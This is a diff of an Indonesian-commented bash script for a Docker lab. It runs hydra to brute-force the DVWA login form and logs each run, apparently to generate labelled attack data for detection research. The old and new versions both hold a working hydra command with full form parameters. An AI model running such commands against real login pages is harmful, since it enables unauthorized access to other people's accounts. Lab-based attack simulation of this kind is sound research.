@@ -1,44 +1,24 @@
-#!/bin/bash
-# brute_force.sh — Skenario S5 & S6: Brute force login
-# attack_type: brute_force
-# expected_severity: medium (high bila berhasil)
-# Ulangi: 6× (S5) / 3× (S6)
-# Alat: hydra
-# Jalankan: LAB_ACK=I_AM_IN_THE_LAB ./lab/scripts/brute_force.sh
+#!/usr/bin/env bash
+# brute_force.sh — Skenario S5/S6: brute force login DVWA.
+# attack_type: brute_force | expected_severity: medium (high bila berhasil)
+# alat: hydra
+# Jalankan di kontainer attacker:
+#   docker compose -f lab/docker-compose.yml exec \
+#     -e LAB_ACK=I_AM_IN_THE_LAB attacker /lab/scripts/brute_force.sh
 
 set -euo pipefail
+# shellcheck source=/dev/null
+source "$(dirname "$0")/_common.sh"
 
-# Safety check - require LAB_ACK
-if [ -z "$LAB_ACK" ] || [ "$LAB_ACK" != "I_AM_IN_THE_LAB" ]; then
-    echo "DITOLAK: Set LAB_ACK=I_AM_IN_THE_LAB sebelum menjalankan skrip ini."
-    exit 1
-fi
+USERLIST="${USERLIST:-/lab/wordlists/users.txt}"
+PASSLIST="${PASSLIST:-/lab/wordlists/passwords.txt}"
+[ -r "$USERLIST" ] || USERLIST="$SCRIPT_DIR/../wordlists/users.txt"
+[ -r "$PASSLIST" ] || PASSLIST="$SCRIPT_DIR/../wordlists/passwords.txt"
 
-# Source safety check
-source "$(dirname "$0")/safety.sh"
+echo "[S5] Brute force login DVWA di $TARGET"
+timeout 180 hydra -I -t 4 -L "$USERLIST" -P "$PASSLIST" -s 80 -f "$TARGET" \
+  http-get-form "/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:F=Login failed" \
+  >/dev/null 2>&1 || true
 
-# Target dan alat bisa di-override via env, tapi harus dalam subnet lab
-TARGET="${TARGET:-172.28.0.20}"
-TOOL="${TOOL:-hydra}"
-
-# Record start time
-START_TS=$(date -u +"%Y-%m-%dT%H:%M:%SZ")
-
-# Jalankan brute force login ke DVWA menggunakan hydra
-# DVWA login: username=admin, password=password (default)
-# -L: list of usernames, -P: list of passwords
-HYDRA_OUTPUT=$(hydra -l admin -P /usr/share/wordlists/common/passwords.txt -s 80 -V -f "$TARGET" http-get-form "/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:F=invalid" 2>&1 | head -5 || true)
-
-# Record end time
-END_TS=$(date -u +"%Y-%m-%dT%H:%M:%SZ")
-
-# Duration estimate: hydra bisa butuh 1-5 menit tergantung wordlist
-DURATION_SECONDS=60
-
-# Tulis ke attack_log.jsonl
-RUN_ID="bf-$(date +%s)"
-cat >> data/raw/attack_log.jsonl <<EOF
-{"run_id":"$RUN_ID","attack_type":"brute_force","expected_severity":"medium","src_ip":"172.28.0.10","dst_ip":"$TARGET","start_ts":"$START_TS","end_ts":"$END_TS","tool":"$TOOL","notes":"Brute force login DVWA dengan hydra, username admin, password wordlist common"}
-EOF
-
-echo "Brute force selesai. Run ID: $RUN_ID"
+log_run "bf-$(date +%s)" "brute_force" "medium" "hydra" \
+  "Brute force form login DVWA dengan wordlist lokal"
